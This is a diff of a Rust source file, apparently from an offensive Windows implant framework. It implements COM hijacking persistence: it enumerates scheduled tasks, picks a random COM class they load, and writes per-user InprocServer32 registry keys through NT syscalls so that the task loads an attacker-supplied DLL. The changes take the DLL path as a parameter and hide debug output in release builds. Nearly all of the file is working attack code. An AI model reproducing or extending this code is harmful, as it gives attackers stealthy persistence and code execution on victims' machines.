@@ -1,16 +1,15 @@
 use crate::com::task_scheduler::*;
 use crate::nt::kernel_objects::close::nt_close;
 use crate::nt::memory::rtl_free_heap::rtl_free_self_process_heap;
-use crate::nt::registry::nt_open_key::{KEY_READ, KEY_WRITE, KEY_WOW64_64KEY, nt_open_key};
+use crate::nt::registry::nt_create_key::*;
+use crate::nt::registry::nt_open_key::{KEY_READ, KEY_WOW64_64KEY, KEY_WRITE, nt_open_key};
 use crate::nt::registry::nt_query_value_key::*;
+use crate::nt::registry::nt_set_value_key::*;
 use crate::nt::registry::rtl_format_current_user_key_path::rtl_format_current_user_key_path;
 use crate::nt::types::{LPVOID, UNICODE_STRING};
 use crate::techniques::discovery::schedtasks::{ScheduledTask, TaskAction, get_scheduled_tasks};
-use crate::{unicode_string, unicode_string_dyn};
 use crate::utils::pick_random_index;
-use crate::nt::registry::nt_create_key::*;
-use crate::nt::registry::nt_set_value_key::*;
-use crate::structures::peb::peb::*;
+use crate::{unicode_string, unicode_string_dyn};
 
 pub const DLL_NAME: &str = "megalodon.dll";
 
@@ -19,7 +18,7 @@ pub struct ComCandidate {
     pub task: ScheduledTask,
     pub class_id: String,
     pub dll_path: String,
-    pub threading_model: String
+    pub threading_model: String,
 }
 
 pub fn schedtask_trigger_filter(sched_task: ScheduledTask) -> bool {
@@ -93,7 +92,8 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
                     KEY_READ | KEY_WOW64_64KEY,
                     std::ptr::null_mut(),
                 ) {
-                    let dll_path = match nt_query_value_key_string( //dll_path
+                    let dll_path = match nt_query_value_key_string(
+                        //dll_path
                         key_handle,
                         &UNICODE_STRING::default(),
                     ) {
@@ -109,7 +109,8 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
                             .unwrap_or_default();
 
                     let _ = nt_close(key_handle);
-                    candidates_v2.push(ComCandidate { //guardamos candidato con el dll_path y el threading model ya completo
+                    candidates_v2.push(ComCandidate {
+                        //guardamos candidato con el dll_path y el threading model ya completo
                         task: candidate_v1.clone(),
                         class_id: class_id.clone(),
                         dll_path,
@@ -131,6 +132,7 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
         }
     }
 
+    #[cfg(debug_assertions)]
     for candidate_v3 in &candidates_v3 {
         println!(
             "[+] Candidato COM: {} ({})",
@@ -141,7 +143,10 @@ pub fn get_sched_com_candidates() -> Result<Vec<ComCandidate>, String> {
     Ok(candidates_v3)
 }
 
-pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String> {
+pub fn create_hcku_registry_keys(
+    candidate: &ComCandidate,
+    dll_path_utf16: Vec<u8>,
+) -> Result<(), String> {
     let hkcu_path = rtl_format_current_user_key_path()?;
     let hkcu_handle = nt_open_key(&hkcu_path, KEY_READ | KEY_WOW64_64KEY, std::ptr::null_mut());
     let _ = rtl_free_self_process_heap(hkcu_path.Buffer as LPVOID);
@@ -180,7 +185,9 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
 
     if state == REG_OPENED_EXISTING_KEY {
         let _ = nt_close(class_handle);
-        return Err("[!] La clave ya existia, este error es raro y no debe de aparecer.".to_string());
+        return Err(
+            "[!] La clave ya existia, este error es raro y no debe de aparecer.".to_string(),
+        );
     }
 
     let inproc_str = "InprocServer32"; //creamos clave root + clsid + inprocserver32 - > metemos dll + threadingmodel si hay
@@ -198,38 +205,15 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
         }
     };
     let _ = nt_close(class_handle);
-    
 
-    let peb = match Peb::new() {
-        Ok(peb) => peb,
-        Err(e) => {
-            let _ = nt_close(inproc_handle);
-            return Err(e.to_string());
-        }
-    };
-    let current_directory = match unsafe { peb.current_directory() } {
-        Some(response) => response,
-        None => {
-            let _ = nt_close(inproc_handle);
-            return Err(
-                "[!] No se ha podido encontrar la ruta del ejecutable recorriendo la PEB, este error es raro."
-                    .to_string(),
-            );
-        }
-    };
-
-    let dll_full_path = if current_directory.ends_with('\\') || current_directory.ends_with('/') {
-        format!("{current_directory}{DLL_NAME}")
-    } else {
-        format!("{current_directory}\\{DLL_NAME}")
-    };
-    let dll_path_utf16: Vec<u8> = dll_full_path
-        .encode_utf16()
-        .chain(std::iter::once(0))
-        .flat_map(|c| c.to_le_bytes())
-        .collect();
-    match nt_set_value_key(inproc_handle, &UNICODE_STRING::default(), REG_SZ, &dll_path_utf16) { //pensaba que era reg_binary, pero no es reg_sz
-        Ok(_) => { },
+    match nt_set_value_key(
+        inproc_handle,
+        &UNICODE_STRING::default(),
+        REG_SZ,
+        &dll_path_utf16,
+    ) {
+        //pensaba que era reg_binary, pero no es reg_sz
+        Ok(_) => {}
         Err(e) => {
             let _ = nt_close(inproc_handle);
             return Err(e);
@@ -244,8 +228,13 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
             .chain(std::iter::once(0))
             .flat_map(|c| c.to_le_bytes())
             .collect();
-        match nt_set_value_key(inproc_handle, &tipo_valor_threading_model, REG_SZ, &threading_model_utf16) {
-            Ok(_) => { },
+        match nt_set_value_key(
+            inproc_handle,
+            &tipo_valor_threading_model,
+            REG_SZ,
+            &threading_model_utf16,
+        ) {
+            Ok(_) => {}
             Err(e) => {
                 let _ = nt_close(inproc_handle);
                 return Err(e);
@@ -258,19 +247,39 @@ pub fn create_hcku_registry_keys(candidate: &ComCandidate) -> Result<(), String>
     Ok(())
 }
 
-pub fn dinamic_com() -> Result<(), String> {
+pub fn dinamic_com(dll_path: String) -> Result<(), String> {
+
+    let dll_path = dll_path.trim();
+
+    if dll_path.is_empty()
+        || !dll_path.to_ascii_lowercase().ends_with(".dll")
+        || dll_path.contains(['<', '>', '"', '|', '?', '*', '\0'])
+    {
+        return Err("[!] El path de la dll no es correcto.".to_string());
+    }
+
+    let dll_path_utf16: Vec<u8> = dll_path
+        .encode_utf16()
+        .chain(std::iter::once(0))
+        .flat_map(|c| c.to_le_bytes())
+        .collect();
+
     let candidates = get_sched_com_candidates()?;
     if candidates.is_empty() {
         return Err("[!] No se encontraron candidatos COM hijackables.".to_string());
     }
     let chosen_candidate = &candidates[pick_random_index(candidates.len())];
+
+    #[cfg(debug_assertions)]
     println!(
         "[+] Candidato elegido: {} ({})",
         chosen_candidate.task.name, chosen_candidate.class_id
     );
 
-    match create_hcku_registry_keys(chosen_candidate) {
-        Ok(_) => println!("[+] Claves en el registro creadas, candidato hijackeado!"),
+    match create_hcku_registry_keys(chosen_candidate, dll_path_utf16) {
+        Ok(_) => {
+
+        }
         Err(e) => {
             return Err(format!(
                 "[!] Ha habido un error creando las claves del candidato a hijackear: {}.",
